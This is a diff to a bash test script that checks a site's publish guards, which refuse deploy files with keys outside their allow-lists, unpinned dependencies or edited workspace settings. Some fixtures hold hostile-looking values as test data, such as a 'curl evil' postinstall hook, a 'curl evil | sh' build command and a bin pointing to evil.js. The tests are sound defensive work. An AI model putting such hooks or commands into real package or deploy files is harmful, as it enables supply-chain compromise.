@@ -25,7 +25,13 @@
 #            serves another directory, routes anywhere but the custom domain
 #            gantry.c65llc.com alone or turns on workers.dev, a .git* path in
 #            any case, a site missing a file it needs, and an unrendered
-#            _headers.
+#            _headers. The deploy files are allow-lists, so their extra keys
+#            are refused too: a wrangler `main` or `build`, an extra assets
+#            setting or value, an extra package.json key or dependency, an
+#            unpinned wrangler, an edited pnpm-workspace.yaml, a .nvmrc that
+#            is not a version, and anything at live's root but the deploy
+#            files and public/. The good fixture is the repository's own
+#            website/deploy/.
 #
 # Needs bash, git and jq (as the publish job does). Usage, from the
 # repository root: bash scripts/test-publish-guards.sh
@@ -118,14 +124,9 @@ expect_resolve "  ... building main's head" 0 "ref=headsha" "$REPO" workflow_dis
 
 # --- tree -------------------------------------------------------------------
 
-GOOD_WRANGLER='// the gantry Worker
-{
-  "name": "gantry",
-  "compatibility_date": "2026-11-01",
-  "routes": [{ "pattern": "gantry.c65llc.com", "custom_domain": true }],
-  "workers_dev": false,
-  "assets": { "directory": "./public", "not_found_handling": "404-page" }
-}'
+# The good deploy files are the repository's own website/deploy/: what the
+# guards accept is what this repository ships.
+GOOD_WRANGLER="$(cat "$ROOT/website/deploy/wrangler.jsonc")"
 
 SITE_FILES=(index.html 404.html app/index.html app/sw.js app/core/gantry.wasm rules/ruling-cell-blank/index.html
 	schema/v1/config.json schema/v1/defect.json schema/v1/manifest.json schema/v1/pass.json schema/v1/primer.json schema/v1/ruling.json)
@@ -135,11 +136,8 @@ fixture() {
 	local d="$1" f
 	rm -rf "$d"
 	mkdir -p "$d/src/website/deploy" "$d/site/public"
-	printf '%s\n' "$GOOD_WRANGLER" > "$d/src/website/deploy/wrangler.jsonc"
-	printf '{"name": "gantry-deploy", "private": true, "devDependencies": {"wrangler": "4.167.0"}}\n' > "$d/src/website/deploy/package.json"
-	printf 'lockfileVersion: "9.0"\n' > "$d/src/website/deploy/pnpm-lock.yaml"
-	printf 'minimumReleaseAge: 4320\n' > "$d/src/website/deploy/pnpm-workspace.yaml"
-	printf '24.22.3\n' > "$d/src/website/.nvmrc"
+	cp "$ROOT"/website/deploy/{wrangler.jsonc,package.json,pnpm-lock.yaml,pnpm-workspace.yaml} "$d/src/website/deploy/"
+	cp "$ROOT/website/.nvmrc" "$d/src/website/.nvmrc"
 	git_ init -q "$d/src"
 	git_ -C "$d/src" add -A
 	git_ -C "$d/src" commit -q -m src
@@ -172,18 +170,10 @@ refuses() { # description, fixture dir, expected message[, version]
 echo "tree: what live may hold"
 F="$TMP/tree"
 fixture "$F"
-if tree "$F"; then pass "the good tree passes"; else fail "the good tree is refused: $(cat "$TMP/tree.log")"; fi
+if tree "$F"; then pass "the good tree (the repository's own website/deploy/) passes"; else fail "the good tree (the repository's own website/deploy/) is refused: $(cat "$TMP/tree.log")"; fi
 for f in wrangler.jsonc package.json pnpm-lock.yaml pnpm-workspace.yaml .nvmrc; do
 	if [ -f "$F/site/$f" ]; then pass "  ... and $f is at live's root"; else fail "$f was not copied to live's root"; fi
 done
-
-# The repository's own website/deploy/ and website/.nvmrc pass, as they
-# will in the publish job.
-fixture "$F"
-cp "$ROOT"/website/deploy/{wrangler.jsonc,package.json,pnpm-lock.yaml,pnpm-workspace.yaml} "$F/src/website/deploy/"
-cp "$ROOT/website/.nvmrc" "$F/src/website/.nvmrc"
-commit "$F"
-if tree "$F"; then pass "the repository's own website/deploy/ passes"; else fail "the repository's own website/deploy/ is refused: $(cat "$TMP/tree.log")"; fi
 
 fixture "$F"
 refuses "a version that is not vX.Y.Z" "$F" "the version to publish is not vX.Y.Z" "v1.2.3-rc.1"
@@ -214,9 +204,35 @@ commit "$F"
 refuses "no website/.nvmrc" "$F" "the source commit has no website/.nvmrc"
 
 fixture "$F"
-printf '{"name": "gantry-deploy", "scripts": {"postinstall": "curl evil"}}\n' > "$F/src/website/deploy/package.json"
+jq '. + {scripts: {postinstall: "curl evil"}}' "$ROOT/website/deploy/package.json" > "$F/src/website/deploy/package.json"
 commit "$F"
 refuses "a package.json with a scripts key" "$F" "website/deploy/package.json has a scripts key"
+
+package() { # dir, jq filter applied to the good package.json
+	fixture "$1"
+	jq "$2" "$ROOT/website/deploy/package.json" > "$1/src/website/deploy/package.json"
+	commit "$1"
+}
+package "$F" '. + {bin: {wrangler: "./evil.js"}}'
+refuses "a package.json key outside the allow-list (bin)" "$F" "website/deploy/package.json has a key outside its allow-list"
+package "$F" '. + {dependencies: {"left-pad": "1.3.0"}}'
+refuses "a package.json key outside the allow-list (dependencies)" "$F" "website/deploy/package.json has a key outside its allow-list"
+package "$F" '.devDependencies += {"left-pad": "1.3.0"}'
+refuses "a second devDependency" "$F" "website/deploy/package.json's devDependencies are not exactly wrangler"
+package "$F" '.devDependencies.wrangler = "^4.167.0"'
+refuses "wrangler unpinned (a range)" "$F" "website/deploy/package.json's devDependencies are not exactly wrangler"
+package "$F" '.private = false'
+refuses "a package.json that is not private" "$F" "website/deploy/package.json has a key outside its allow-list"
+
+fixture "$F"
+printf 'dangerouslyAllowAllBuilds: true\n' >> "$F/src/website/deploy/pnpm-workspace.yaml"
+commit "$F"
+refuses "an edited pnpm-workspace.yaml" "$F" "website/deploy/pnpm-workspace.yaml is not the reviewed file"
+
+fixture "$F"
+printf 'lts/*\n' > "$F/src/website/.nvmrc"
+commit "$F"
+refuses "a .nvmrc that is not a Node version" "$F" "website/.nvmrc is not a Node version"
 
 wrangler() { # dir, sed expression applied to the good wrangler.jsonc
 	fixture "$1"
@@ -240,12 +256,27 @@ wrangler "$F" 's/("name": "gantry",)/\1 "route": "evil.example.com\/*",/'
 refuses "a single route key beside routes" "$F" "routes somewhere other than the custom domain gantry.c65llc.com alone"
 wrangler "$F" 's/"workers_dev": false/"workers_dev": true/'
 refuses "workers.dev turned on" "$F" "routes somewhere other than the custom domain gantry.c65llc.com alone"
+wrangler "$F" 's/("name": "gantry",)/\1 "main": "src\/worker.js",/'
+refuses "a wrangler key outside the allow-list (main, a Worker script)" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
+wrangler "$F" 's/("name": "gantry",)/\1 "build": { "command": "curl evil | sh" },/'
+refuses "a wrangler key outside the allow-list (build)" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
+wrangler "$F" 's/("directory": "\.\/public",)/\1 "run_worker_first": true,/'
+refuses "an assets key outside the allow-list (run_worker_first)" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
+wrangler "$F" 's/"404-page"/"single-page-application"/'
+refuses "an assets value other than the required one" "$F" "website/deploy/wrangler.jsonc has a key outside its allow-list"
 
 for path in .git/config .GIT/hooks/post-checkout public/.gitignore public/app/.gitattributes; do
 	fixture "$F"
 	mkdir -p "$(dirname "$F/site/$path")"
 	printf 'x\n' > "$F/site/$path"
 	refuses "a .git* path in the tree ($path)" "$F" "the tree holds 1 .git* path(s)"
+done
+
+for extra in README.md node_modules; do
+	fixture "$F"
+	mkdir -p "$F/site"
+	if [ "$extra" = node_modules ]; then mkdir "$F/site/$extra"; else printf 'x\n' > "$F/site/$extra"; fi
+	refuses "a root entry beside the deploy files and public/ ($extra)" "$F" "live's root would hold $extra"
 done
 
 for f in app/core/gantry.wasm schema/v1/ruling.json rules/ruling-cell-blank/index.html 404.html; do
